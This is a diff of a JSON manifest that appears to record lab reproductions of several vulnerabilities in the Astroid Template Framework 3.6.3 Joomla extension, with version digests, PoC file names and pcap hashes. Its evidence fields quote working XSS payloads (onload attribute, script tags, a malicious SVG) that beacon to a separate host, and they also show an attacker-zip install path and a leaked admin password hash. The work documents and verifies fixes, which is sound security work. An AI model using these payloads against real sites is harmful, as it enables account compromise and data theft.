@@ -4,10 +4,21 @@
   "version": "3.6.3",
   "image": {
     "tag": "astroid:3.6.3",
-    "digest": "sha256:35919400845191c5bf969514b1024fbb6f51ea0133f6c3fed0d3504da007b7b6",
+    "digest": "sha256:b3f1f50fbf862847d980fdd89afae613721d4a95100f52f9b0ef902cbee17c66",
     "role": "repro",
-    "tar_sha256": "df7020b1f07dad12c100d65b08fca9daad812b64507d60cdb9fd6f5319a9a4dd",
-    "tar_bytes": 1138514432
+    "tar_sha256": "897184ee209c7bee4fc8c066b54cad25a9a4620d5d530f6257ddfe39e99b8456",
+    "tar_bytes": 1618436608,
+    "slimming": {
+      "profile": "repro-rebuild",
+      "before_bytes": 1796535808,
+      "after_bytes": 1582261563,
+      "methods": [
+        "flatten-docker-export-oci-rebuild (squash multi-layer image to single layer; filesystem unchanged)",
+        "before_bytes from pre-flatten image tar size recorded in slim batch log (original multi-layer image not present locally)",
+        "after_bytes from docker image inspect .Size of the final merged image"
+      ],
+      "verified_digest": "sha256:b3f1f50fbf862847d980fdd89afae613721d4a95100f52f9b0ef902cbee17c66"
+    }
   },
   "cves": [
     {
@@ -17,27 +28,83 @@
       "evidence": "as moduleedit (com_templates 403) saved mod_astroid_layout via com_modules module.save with dynamic-content alias injection; GET / rendered the Joomla admin bcrypt hash $2y$10$GWbHdJowf2qK8XQ7UWTe9uHisWOPh7svIn4csQmkqdhYvUe4e3vXm; patched 4.0.0 stored no layout and leaked nothing",
       "poc": "poc/cve-2026-154612.py",
       "report": "REPORT-CVE-2026-154612.md",
-      "verified_on": "sha256:35919400845191c5bf969514b1024fbb6f51ea0133f6c3fed0d3504da007b7b6",
-      "verified_at": "2026-12-22T21:15:35Z",
+      "verified_on": "sha256:b3f1f50fbf862847d980fdd89afae613721d4a95100f52f9b0ef902cbee17c66",
+      "verified_at": "2026-12-26T13:26:59Z",
       "nonce": "RV-e73892cc9732ba76700e4408",
       "pcap": "evidence/CVE-2026-154612.pcap",
-      "pcap_sha256": "761698edd7d5b73e758b560b9e03c3d50205a82f232e48af7a5cbd95dda52c5f",
-      "pcap_packets": 263
+      "pcap_sha256": "94a0844d6e1f70ceca511bab7a752088a7261301d7ca22a8e8971f6302feb533",
+      "pcap_packets": 265
     },
     {
       "id": "CVE-2026-154611",
       "title": "Arbitrary extension installation through the Astroid template installer (com_ajax astroid=installTemplate) by a backend user with only manage-templates permission",
       "verdict": "PASS",
-      "evidence": "as tplmgr (com_installer 403, com_templates 200) POST com_ajax&astroid=installTemplate with url=http://172.17.0.1:39723/com_astroidpoc.zip answered status=success; the target downloaded the attacker zip and the installed component /components/com_astroidpoc/astroidpoc.php echoed the nonce; patched 4.0.0 refused and installed nothing",
+      "evidence": "as tplmgr (com_installer 403, com_templates 200) POST com_ajax&astroid=installTemplate with url=http://172.17.0.1:34701/com_astroidpoc.zip answered status=success; the target downloaded the attacker zip and the installed component /components/com_astroidpoc/astroidpoc.php echoed the nonce; patched 4.0.0 refused and installed nothing",
       "poc": "poc/cve-2026-154611.py",
       "report": "REPORT-CVE-2026-154611.md",
-      "verified_on": "sha256:35919400845191c5bf969514b1024fbb6f51ea0133f6c3fed0d3504da007b7b6",
-      "verified_at": "2026-12-22T21:17:25Z",
+      "verified_on": "sha256:b3f1f50fbf862847d980fdd89afae613721d4a95100f52f9b0ef902cbee17c66",
+      "verified_at": "2026-12-26T13:27:27Z",
       "nonce": "RV-3959df91d2bf93c573d9dc1b",
       "pcap": "evidence/CVE-2026-154611.pcap",
-      "pcap_sha256": "dc6a38cc675e9208922eee5e0ca6d596e020b685b9d202173ebab4a21de57f16",
-      "pcap_packets": 206,
+      "pcap_sha256": "7386b25c07a6a6e91851add7880a7e0dece457a9cced8fef80d815ac74b062b1",
+      "pcap_packets": 207,
       "discovered_from": "CVE-2026-154612"
+    },
+    {
+      "id": "CVE-2026-154646",
+      "title": "Reflected XSS in the body class of Astroid Template Framework 3.6.3 (Joomla extension) via the view request parameter",
+      "verdict": "PASS",
+      "evidence": "3.6.3 option=com_ajax&view=<crafted>&format=html returned HTTP 200 with body tag '<body class=\"site astroid-framework com-ajax view-featured\" onload=\"window.__astroid_xss=1;new Image().src=\\'http://172.17.0.1:38088/b?n=RV-68ea8af4ce9b17974b7bd110&f=onload\\'\" layout-default guest-user astroid-header-hori'; headless Chromium victim executed injected onload (window.__astroid_xss=1, onload_attr=\"window.__astroid_xss=1;new Image().src='http://172.17.0.1:38088/b?n=RV-68ea8af4ce9b17974b7bd110&f=onload'\") and beaconed nonce RV-68ea8af4ce9b17974b7bd110 from 172.17.0.4; 4.0.0 control rendered sanitised class '<body class=\"site astroid-framework com-ajax view-featuredonloadwindow.__astroid_xss1newImage.srchttp172.17.0.138088bnRV-68ea8af4ce9b17974b7bd110fonload layout-', no execution, no beacon; baseline no execution",
+      "poc": "poc/cve-2026-154646.py",
+      "report": "REPORT-CVE-2026-154646.md",
+      "verified_on": "sha256:b3f1f50fbf862847d980fdd89afae613721d4a95100f52f9b0ef902cbee17c66",
+      "verified_at": "2026-12-26T13:28:09Z",
+      "nonce": "RV-68ea8af4ce9b17974b7bd110",
+      "pcap": "evidence/CVE-2026-154646.pcap",
+      "pcap_sha256": "a0437000100b57c48b9820ab947ec87ac254ecff6f272c6e9b013c126454516f",
+      "pcap_packets": 1117
+    },
+    {
+      "id": "CVE-2026-154645",
+      "title": "Stored XSS in the author box, Open Graph meta tags and article type output of Astroid Template Framework 3.6.3 (Joomla extension)",
+      "verdict": "PASS",
+      "evidence": "admin POST user.save with jform[params][astroid_author_aboutme]=<script>window.__astroid_xss=1;new Image().src='http://172.17.0.1:38089/x?n=RV-4743e09eaea226e1abdbbbfb&f=authorbox'</script> on 3.6.3 stored the script raw (filter=raw) and the guest article page rendered <p class=\"author-description\"><script>... (snippet '>\\n      </div>\\n               <p class=\"author-description\"><script>window.__astroid_xss=1;new Image().src=\\'http://172.17.0.1:38089/x?n=RV-4743e09eaea226e1abdbbbfb&f=authorbox\\'</sc'); headless Chromium guest executed it (window.__astroid_xss=1) and beaconed nonce RV-4743e09eaea226e1abdbbbfb from 172.17.0.4; 4.0.0 control stored a sanitised aboutme and served no executable script, no execution, no beacon; baseline no execution",
+      "poc": "poc/cve-2026-154645.py",
+      "report": "REPORT-CVE-2026-154645.md",
+      "verified_on": "sha256:b3f1f50fbf862847d980fdd89afae613721d4a95100f52f9b0ef902cbee17c66",
+      "verified_at": "2026-12-26T13:28:46Z",
+      "nonce": "RV-4743e09eaea226e1abdbbbfb",
+      "pcap": "evidence/CVE-2026-154645.pcap",
+      "pcap_sha256": "b97aeff629e2f44a29ebd5a580da12e8a3ffc506f8bfdad5c7ede664f98cd00e",
+      "pcap_packets": 1318
+    },
+    {
+      "id": "CVE-2026-154644",
+      "title": "Stored XSS through the custom code fields of menu items in Astroid Template Framework 3.6.3 (Joomla extension)",
+      "verdict": "PASS",
+      "evidence": "non-Super-User actor menuedit (group Administrator, com_menus core.admin) POST com_menus item.save on 3.6.3 with jform[params][astroid_beforehead]=<script>window.__menu_xss=1;new Image().src=\"http://172.17.0.1:38090/x?n=RV-e943d7fdad2b503927961498&f=menuitem\"</script> -> 'Menu item saved.'; guest front page /index.php?Itemid=101 rendered the raw script in <head> (snippet '\"http://127.0.0.1:18180/index.php\",\"name\":\"Home\"}}]}</script>\\n <!-- joomla head -->\\n    <!-- head styles -->\\n   <script>window.__menu_xss=1;new Image().src=\"http://172.17.0.1:38090/x?n=RV-e943d7fdad2b'); headless Chromium guest executed it (window.__menu_xss=1) and beaconed nonce RV-e943d7fdad2b503927961498 from 172.17.0.5; 4.0.0 control discarded the custom code for the same actor (no script in page, no execution, no beacon); baseline no execution",
+      "poc": "poc/cve-2026-154644.py",
+      "report": "REPORT-CVE-2026-154644.md",
+      "verified_on": "sha256:b3f1f50fbf862847d980fdd89afae613721d4a95100f52f9b0ef902cbee17c66",
+      "verified_at": "2026-12-26T13:29:23Z",
+      "nonce": "RV-e943d7fdad2b503927961498",
+      "pcap": "evidence/CVE-2026-154644.pcap",
+      "pcap_sha256": "27ff253151a6e94f2898fc97c5809033b5c98eff8f15362f534abd7e02b72fe2",
+      "pcap_packets": 1412
+    },
+    {
+      "id": "CVE-2026-154648",
+      "title": "Stored XSS through SVG files uploaded in the Astroid media manager of Astroid Template Framework 3.6.3 (Joomla extension)",
+      "verdict": "PASS",
+      "evidence": "admin multipart POST /administrator/index.php?option=com_ajax&astroid=media&action=upload&media=images with file=astroidpoc-RV-31ee47ffef27554ed097e535-1798291774.svg containing <script>window.__svg_xss=1;new Image().src='http://172.17.0.1:38091/x?n=RV-31ee47ffef27554ed097e535'</script> on 3.6.3 answered '{\"status\":\"success\",\"code\":200,\"data\":{\"filepath\":\"\\\\/var\\\\/www\\\\/html\\\\/images\\\\/astroidpoc-RV-31ee47ffef27554ed097e535-1798291774.svg\",\"filename\":\"astroidpoc-RV-31'; guest GET http://127.0.0.1:18180/images/astroidpoc-RV-31ee47ffef27554ed097e535-1798291774.svg returned HTTP 200 image/svg+xml with the raw script; headless Chromium guest executed it (window.__svg_xss=1) and beaconed nonce RV-31ee47ffef27554ed097e535 from 172.17.0.4; 4.0.0 control rejected the identical upload ('{\"status\":\"error\",\"code\":0,\"message\":\"This file type is not supported.\"}'), SVG URL stayed 404, no execution, no beacon; baseline 404 no execution",
+      "poc": "poc/cve-2026-154648.py",
+      "report": "REPORT-CVE-2026-154648.md",
+      "verified_on": "sha256:b3f1f50fbf862847d980fdd89afae613721d4a95100f52f9b0ef902cbee17c66",
+      "verified_at": "2026-12-26T13:29:56Z",
+      "nonce": "RV-31ee47ffef27554ed097e535",
+      "pcap": "evidence/CVE-2026-154648.pcap",
+      "pcap_sha256": "47c4d4e863a19b2eee9825b2c5b588e17fbf442e22e7d24731b7e77330f6f1bf",
+      "pcap_packets": 309
     }
   ]
 }
